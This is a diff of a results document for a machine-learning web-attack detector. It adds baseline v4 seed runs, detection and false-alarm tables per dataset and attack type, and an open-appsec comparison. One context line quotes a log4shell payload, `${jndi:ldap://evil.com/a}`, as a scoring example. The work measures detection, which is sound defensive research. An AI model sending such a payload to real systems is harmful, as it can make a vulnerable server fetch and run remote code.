@@ -1,4 +1,4 @@
-# Model results: baseline v1, v2 and v3
+# Model results: baseline v1 to v4
 
 Results of steps M1–M3 of the [model plan](model-plan.md): v1 and v2 on 3 December 2026, v3 on
 4 December 2026. The numbers come from `data/processed/model/baseline-v{1,2,3}/manifest.json`,
@@ -8,7 +8,8 @@ Results of steps M1–M3 of the [model plan](model-plan.md): v1 and v2 on 3 Dece
 `data/processed/model/ablations-v3/manifest.json`, and [step B1](#step-b1-http-urls-and-standard-header-values)
 from `data/processed/model/b1-*/manifest.json`, and [steps B2 and B3](#steps-b2-and-b3-a-threshold-for-each-location-long-values-in-parts)
 from `data/processed/model/b2-*/` and `b3-*/`, and [step B4](#step-b4-attack-data-for-deserialization-cmdi-and-log4shell)
-from `data/processed/model/b4-*/manifest.json`.
+from `data/processed/model/b4-*/manifest.json`. [Baseline v4](#baseline-v4) (6 December 2026)
+comes from `data/processed/model/baseline-v4/`, `seeds-v4/` and the `v4-*` folders.
 
 ## How to read the tables
 
@@ -27,7 +28,11 @@ from `data/processed/model/b4-*/manifest.json`.
 ## Summary (v3, option C)
 
 From v3, option C (all headers) is the main result. The v2 column is option C of v2, so both
-columns score the same headers. Detection / false alarms at the validation threshold.
+columns score the same headers. Detection / false alarms at the validation threshold. These are
+the numbers of one model each (`baseline-v2`, `baseline-v3`: seed 2026) on the whole test sets.
+The means of 5 seeds are in [seed runs](#seed-runs), and the open-appsec comparison uses samples
+of the test sets, so the same rate can differ a little there (ECML false alarms: 11.8% here,
+11.11% as the seed mean, 11.9% on the open-appsec sample).
 
 | Test set | v2 C | v3 C | v3 C AUC (v2) | v3 C at 1% on the set (v2) | v3 B | v3 C OR rule |
 |---|---|---|---|---|---|---|
@@ -1042,6 +1047,175 @@ object in a cookie looks the same as an attack object; a rule on the decoded str
 model that reads the decoded object, is a better next step. For log4shell, try the B3 split
 scoring on the new models.
 
+## Baseline v4
+
+On 6 December 2026. v4 is the v3 setting (weight sqrt(copies), alpha 1e-6, 3 passes, type cap
+25%, feature version 2, base64, threshold method distinct; no grid) on `training-set-v4`. The
+training set is `training-set-v3` plus the fixes that were kept (see the
+[model plan](model-plan.md#baseline-v4)):
+
+| Origin | Step | Training rows |
+|---|---|---|
+| `url-http` | B1 | 50,000 |
+| `header-std` | B1 | 49,962 |
+| `b4-cmdi` | B4 | 7,998 |
+| `b4-log4shell` | B4 | 3,198 |
+
+Not in v4: the B4 deserialization rows, the threshold for each location (B2) and the scoring in
+parts (B3). The numbers come from `data/processed/model/baseline-v4/manifest.json`,
+`baseline-v4/eval/manifest.json`, `seeds-v4/`, `v4-vs-b1/`, `v4-vs-b1-request/`, `v4-vs-v3/`,
+`v4-vs-v3-request/`, `v4-check-set/`, `threshold-methods-v2/` and `openappsec-compare-v4/`
+(each `manifest.json`).
+
+Checks:
+
+- The validation and injected-test requests of `training-set-v4` are the same as those of
+  `training-set-v3` (the same content hash).
+- Seed 2026 of `seeds-v4` gives exactly `baseline-v4`: the same coefficients and thresholds.
+- `threshold-methods-v2` gives the same v2 and v3 results as `threshold-methods-v1`.
+- `training-set-v4` is not `training-set-v3-b4` without the deser rows: all B4 rows are put in
+  with one generator, so without deser they go to other places. So `seeds-v4` is a new run, and it
+  is also the confirmation run of cmdi and log4shell together.
+
+Time and memory (with the memory limit): build 10 minutes, training 11, feature cache 2.5, 5 seeds
+with scoring 11.5, evaluation 7; the largest process used at most 4.9 GB.
+
+### Seed runs: v2, v3 and v4 (option C)
+
+Each cell: the mean of the 5 seeds (2026–2030), then the lowest and the highest value, in %. v2
+uses its threshold method (request); v3 and v4 use distinct.
+
+| Test set | Detection v2 | Detection v3 | Detection v4 | False alarms v2 | False alarms v3 | False alarms v4 | AUC v3 | AUC v4 |
+|---|---|---|---|---|---|---|---|---|
+| Validation | 96.48 (96.00–97.49) | 98.37 (97.76–98.61) | 98.70 (98.61–98.79) | 0.32 (0.24–0.41) | 0.76 (0.45–1.61) | 1.05 (0.46–2.15) | 0.9986 | 0.9986 |
+| Injected test | 96.60 (95.71–97.87) | 98.77 (98.11–99.07) | 98.99 (98.88–99.05) | 0.11 (0.06–0.23) | 0.24 (0.17–0.28) | 0.33 (0.21–0.39) | 0.9993 | 0.9992 |
+| CSIC 2010 | 15.01 (14.04–16.39) | 18.68 (17.34–19.57) | 19.56 (19.48–19.72) | 0.00 (0.00–0.01) | 0.02 (0.01–0.03) | 0.05 (0.04–0.06) | 0.6117 | 0.6105 |
+| SR-BH 2020 | 42.16 (32.33–72.61) | 73.82 (72.37–75.27) | 48.94 (45.06–55.19) | 7.22 (3.91–18.63) | 19.01 (18.67–19.33) | 6.83 (6.09–7.83) | 0.8314 | 0.8453 |
+| SR-BH 2020, X-WAD labels | 38.48 (28.27–70.84) | 72.09 (70.70–73.51) | 43.59 (39.97–49.24) | 0.88 (0.11–3.85) | 3.90 (3.85–4.06) | 0.35 (0.28–0.47) | 0.8994 | 0.9084 |
+| ECML/PKDD 2007 | 86.30 (84.00–90.17) | 92.43 (91.48–93.03) | 92.84 (92.59–93.09) | 3.99 (3.19–6.10) | 11.11 (8.64–13.68) | 12.87 (12.46–13.24) | 0.9603 | 0.9604 |
+| ModSec-WP | 78.69 (78.18–79.78) | 91.58 (90.26–92.73) | 92.69 (92.33–92.96) | 0.05 (0.04–0.07) | 0.34 (0.16–0.55) | 0.47 (0.27–0.75) | 0.9777 | 0.9836 |
+| ATRDF 2023 | 32.98 (32.64–34.11) | 35.27 (34.29–37.73) | 39.03 (38.60–39.30) | 0.00 (0.00–0.00) | 0.00 (0.00–0.01) | 0.29 (0.01–1.36) | 0.7979 | 0.8028 |
+| ModSecurity logs (body logged) | 8.50 (5.80–12.47) | 25.85 (17.09–31.09) | 36.08 (30.80–49.44) | – | – | – | – | – |
+
+The detection of the v4 seeds is closer together than that of the v3 seeds on most sets (for
+example ATRDF 38.60–39.30 against 34.29–37.73), but not on SR-BH and the ModSecurity logs.
+
+### v4 against `b1-both` and v3
+
+The mean of the 5 seeds, option C, method distinct. Detection / false alarms in %:
+
+| Set | v3 (`seeds-v3`) | `b1-both` | v4 (`seeds-v4`) |
+|---|---|---|---|
+| Validation | 98.37 / 0.76 | 98.44 / 1.22 | 98.70 / 1.05 |
+| Injected test | 98.77 / 0.24 | 98.85 / 0.30 | 98.99 / 0.33 |
+| ModSec-WP | 91.58 / 0.34 | 91.91 / 0.97 | 92.69 / 0.47 |
+| ECML | 92.43 / 11.11 | 92.23 / 10.86 | 92.84 / 12.87 |
+| SR-BH X-WAD | 72.09 / 3.90 | 42.29 / 0.31 | 43.59 / 0.35 |
+| ATRDF | 35.27 / 0.00 | 35.79 / 0.04 | 39.03 / 0.29 |
+| CSIC | 18.68 / 0.02 | 18.36 / 0.02 | 19.56 / 0.05 |
+| ModSecurity logs (detection) | 25.85 | 24.93 | 36.08 |
+
+With the method request (1% of the normal validation requests), the validation detection is
+98.54 (v3), 98.37 (`b1-both`) and 98.61 (v4).
+
+Effects, paired by seed, in points: mean (lowest to highest) and the number of seeds with the
+sign of the mean. **Bold** means clear: at least 4 of 5 seeds agree in sign and the mean is
+larger than the seed spread of the base. For the method request, only the mean and the sign
+count.
+
+| Effect | Validation det. | Validation FA | Injected test FA | ModSec-WP det. | ECML FA | SR-BH X-WAD det. | SR-BH X-WAD FA | ATRDF det. | ATRDF FA | CSIC FA | ModSecurity logs det. |
+|---|---|---|---|---|---|---|---|---|---|---|---|
+| v4 − `b1-both`, distinct | +0.26 (−0.22 to +0.63) 4/5 | −0.18 (−1.91 to +1.74) 3/5 | +0.03 (−0.29 to +0.18) 3/5 | +0.78 (+0.11 to +1.72) 5/5 | +2.01 (−0.46 to +7.01) 3/5 | +1.30 (−4.09 to +8.34) 3/5 | +0.04 (−0.07 to +0.17) 3/5 | +3.24 (+0.69 to +5.13) 5/5 | **+0.25 (−0.16 to +1.35) 4/5** | **+0.04 (+0.02 to +0.06) 5/5** | +11.15 (−6.63 to +25.42) 4/5 |
+| `b1-both` seed spread | 0.67 | 2.15 | 0.33 | 2.24 | 7.49 | 6.76 | 0.12 | 4.15 | 0.17 | 0.03 | 22.82 |
+| v4 − v3, distinct | +0.34 (+0.00 to +1.03) 4/5 | +0.29 (−0.15 to +1.08) 3/5 | +0.09 (+0.00 to +0.18) 4/5 | +1.11 (−0.40 to +2.40) 4/5 | +1.76 (−0.78 to +4.28) 4/5 | **−28.50 (−31.52 to −21.46) 5/5** | **−3.55 (−3.70 to −3.38) 5/5** | **+3.77 (+1.28 to +4.86) 5/5** | **+0.28 (+0.00 to +1.36) 4/5** | **+0.04 (+0.03 to +0.04) 5/5** | +10.23 (+3.33 to +25.51) 5/5 |
+| v3 seed spread | 0.85 | 1.16 | 0.11 | 2.47 | 5.04 | 2.81 | 0.21 | 3.44 | 0.01 | 0.02 | 14.00 |
+| v4 − `b1-both`, request | +0.24 3/5 | +0.12 3/5 | +0.15 4/5 | +0.86 3/5 | +3.44 3/5 | +2.25 4/5 | +0.02 3/5 | +4.18 5/5 | +0.24 3/5 | **+0.32 4/5** | +11.86 4/5 |
+| v4 − v3, request | +0.07 3/5 | −0.15 4/5 | +0.06 2/5 | +0.47 4/5 | −1.31 3/5 | **−29.29 5/5** | **−4.25 5/5** | +3.22 5/5 | +0.02 2/5 | **+0.30 4/5** | +5.92 4/5 |
+
+The ranking (AUC, and the detection at 1% false alarms on the set), option C:
+
+| Effect | ModSec-WP AUC | ECML det. at 1% | SR-BH X-WAD det. at 1% | ATRDF det. at 1% |
+|---|---|---|---|---|
+| v4 − `b1-both` | **−0.0058 5/5** | **−7.03 5/5** | +2.65 3/5 | **+1.79 5/5** |
+| v4 − v3 | +0.0060 5/5 | −8.61 5/5 | **+25.41 5/5** | +0.82 4/5 |
+
+Per attack type (option C, distinct), the clear effects and the large ones:
+
+| Set and type | v4 − `b1-both` | v4 − v3 |
+|---|---|---|
+| ATRDF log4shell | **+31.45 5/5** (0.65% → 32.10%) | **+30.74 5/5** |
+| ATRDF sqli | +5.35 5/5 | **+5.55 5/5** |
+| ATRDF cmdi | −10.86 2/5 | −5.41 1/5 |
+| ModSec-WP cmdi | +9.50 5/5 | +12.41 5/5 |
+| ModSec-WP xss | **+1.35 5/5** | +0.74 4/5 |
+| ECML path traversal | +2.38 5/5 | **+2.79 5/5** |
+| ECML ldapi | −2.10 5/5 | **−2.36 5/5** |
+| ECML xss | +0.13 4/5 | **−1.16 5/5** |
+| SR-BH X-WAD cmdi | +2.84 3/5 | **−5.20 4/5** |
+| SR-BH X-WAD sqli / crlf / X-WAD rows | +1.79 / +1.58 / +0.89 | **−28.62 / −70.02 / −39.49** |
+
+The B4 check set (865 requests with the val part of the B4 values; `v4-check-set`), detection in
+%, mean of the 5 seeds: cmdi 49.4 (`b1-both`) → 96.5 (v4), log4shell 17.9 → 98.1,
+deserialization 2.2 → 2.8 (not in v4). The runs with one addition alone gave 97 and 99.
+
+### What v4 shows
+
+- **cmdi and log4shell work together.** The gains of the B4 runs with one addition stay: ATRDF
+  log4shell 0.65% → 32.10% (clear; log4shell alone: 36.8%), check set cmdi 96.5% and log4shell
+  98.1%. ModSec-WP cmdi +9.5 is not measurable (the `b1-both` spread is 15.9).
+- **Against `b1-both`, the costs of B4 stay:** ECML detection at 1% false alarms on the set
+  −7.0 (clear, as with cmdi alone), ModSec-WP AUC −0.0058 (clear), and small ATRDF (+0.25) and
+  CSIC (+0.04) false-alarm rises. Validation does not change measurably.
+- **Against v3, SR-BH is the large change, and it comes from B1:** SR-BH X-WAD detection −28.5
+  and false alarms −3.55 (both clear). As step B1 showed, about half of the v3 detections there
+  came from the cookie value `http://www.example.com`, a normal value that many attack requests
+  carry too. At 1% false
+  alarms on the set, v4 finds much more (+25.4, clear), so the ranking is better. Compare SR-BH
+  only with runs that have the `http://` fix.
+- **ATRDF cmdi depends on the seed:** each model finds either 74.1% or 46.9%. v3 had 74.1% with
+  seed 2026 only; `b1-both` with 2 seeds; all 5 v4 seeds have 46.9%. So the drop of the single
+  model (`baseline-v3` 74.1% → `baseline-v4` 46.9%) is not a measured effect.
+- **The test results are not a fair estimate of the gain.** The B4 types were chosen from
+  test-set errors. Validation (+0.34 against v3) does not change measurably.
+
+### Final model `baseline-v4` (seed 2026)
+
+Option C, detection / false alarms at the validation threshold, on the whole test sets. One model,
+so read it with the seed table above.
+
+| Test set | v3 C | v4 C | v4 C AUC (v3) | v4 C at 1% on the set (v3) | v4 B | v4 C OR rule (v3) |
+|---|---|---|---|---|---|---|
+| Injected test | 99.07% / 0.21% | 98.88% / 0.21% | 0.9992 (0.9992) | – | 99.08% / 0.42% | – |
+| ModSec-WP | 91.89% / 0.43% | 92.96% / 0.27% | 0.9841 (0.9771) | 94.64% (92.59%) | 93.55% / 0.45% | 92.96% / 0.28% (91.89%) |
+| ECML/PKDD 2007 | 92.95% / 11.84% | 92.63% / 13.24% | 0.9589 (0.9619) | 60.68% (76.76%) | 90.11% / 12.88% | 92.84% / 15.48% (93.12%) |
+| SR-BH 2020, X-WAD labels | 73.51% / 3.88% | 42.94% / 0.32% | 0.8994 (0.8940) | 49.28% (30.92%) | 46.09% / 0.39% | 43.46% / 0.40% (74.03%) |
+| SR-BH 2020, original labels | 75.27% / 19.30% | 48.49% / 6.50% | 0.8403 (0.8313) | 11.62% (12.10%) | 52.01% / 7.04% | 49.17% / 6.57% (75.95%) |
+| ATRDF | 37.73% / 0.01% | 39.01% / 0.01% | 0.7850 (0.7906) | 40.98% (38.80%) | 36.32% / 0.11% | 39.01% / 0.01% (37.73%) |
+| CSIC 2010 | 19.40% / 0.02% | 19.54% / 0.06% | 0.6064 (0.6098) | 20.22% (21.13%) | 19.86% / 0.08% | 24.49% / 0.06% (24.35%) |
+| ModSecurity logs (attacks only, body logged) | 29.84% | 33.36% | – | – | 39.41% | 91.79% (91.45%) |
+
+Validation (option C, threshold 1.295): detection 98.61%, false alarms 0.46% on untouched
+requests and 0.47% on swap requests, AUC 0.9987. v3: threshold 2.173, 98.61%, 0.45%, 0.43%.
+
+Per attack type (option C): ATRDF log4shell 1.7% → 32.3%, ATRDF sqli 52.8% → 57.3%, ATRDF cmdi
+74.1% → 46.9% (the seed effect above), ModSec-WP cmdi 48.4% → 61.3%, SR-BH X-WAD cmdi 92.0% →
+85.4%.
+
+Thresholds (`threshold-methods-v2`, option C): with the method request, v4 gets the threshold
+0.524 (0.92% false alarms, 99.01% detection); the most frequent false-alarm value is a query
+value `g-xxxxxxxxxxxxxxx` (37 requests). The method distinct counts it once: threshold 1.295,
+0.46% false alarms. The v4 scores are on a lower scale than the v3 scores (distinct threshold
+1.295 against 2.173), so compare thresholds only within a model.
+
+### Against open-appsec (sample)
+
+The same 55,000 sampled requests and open-appsec events as for v2 and v3 (no new WAF run). The
+table is in the [open-appsec comparison](openappsec-comparison.md#baseline-v3-and-v4-against-open-appsec).
+On the sample, v4 option C finds: ModSec-WP 92.7% / 0.28% (open-appsec High+ 86.7% / 4.4%),
+ECML 92.2% / 13.2% (20.2% / 0.3%), SR-BH X-WAD 44.3% / 0.13% (63.2% / 1.1%), ATRDF 32.0% / 0%
+(63.9% / 12.7%), CSIC 19.6% / 0.10% (20.8% / 2.6%), ModSecurity logs 32.8%, or 92.8% with the
+rule (87.4%).
+
 ## v3 findings
 
 1. **`http://` is the problem, not URLs.** 383 of 400 sampled SR-BH false alarms (X-WAD
@@ -1053,7 +1227,7 @@ scoring on the new models.
    alone (`${jndi:ldap://evil.com/a}`) gets 4.55 (v2 1.84), but the ATRDF value gets −3.42: the
    many n-grams of the URL look normal, and the row is scaled to length 1, so the few `${jndi:`
    n-grams count little. Option C finds 1.7% of the ATRDF log4shell requests.
-3. **ECML false alarms rose to 11.8%** (option C), because the thresholds are lower. Most come
+3. **ECML false alarms rose to 11.8%** (`baseline-v3`, option C, whole test set), because the thresholds are lower. Most come
    from synthetic ECML headers: `Cookie2: $Version="2"` (97 of 400 sampled false
    alarms; 2.62, v2 0.96) and `Pragma` or `Cache-Control` values with quotes, such as `6='u'`.
    ECML normal values are random strings (finding 9 of v2).
@@ -1191,7 +1365,7 @@ Option C is worse now, for a reason that can be fixed (finding 4 below).
 
 | Problem | Where | Measured |
 |---|---|---|
-| False alarms on random synthetic values and headers | ECML | 11.8% (option C). After step B1 (header values), no seed has the `Cookie2: $Version` false alarms (v3: 3 of 5 seeds; both fixes: 2 of 5), but the rate did not fall measurably |
+| False alarms on random synthetic values and headers | ECML | 11.8% (`baseline-v3`, option C; the mean of the 5 seeds is 11.11%). After step B1 (header values), no seed has the `Cookie2: $Version` false alarms (v3: 3 of 5 seeds; both fixes: 2 of 5), but the rate did not fall measurably |
 | `http://` URL values look like attacks | SR-BH | 383 of 400 sampled false alarms. Fixed in [step B1](#step-b1-http-urls-and-standard-header-values): SR-BH X-WAD false alarms 3.90% → 0.31%; about half of the v3 SR-BH detection came from this cookie |
 | A short payload inside a long normal value | ATRDF log4shell | 1.7% found |
 | No deserialization payloads in training | ATRDF cookies ("other") | 0% found |
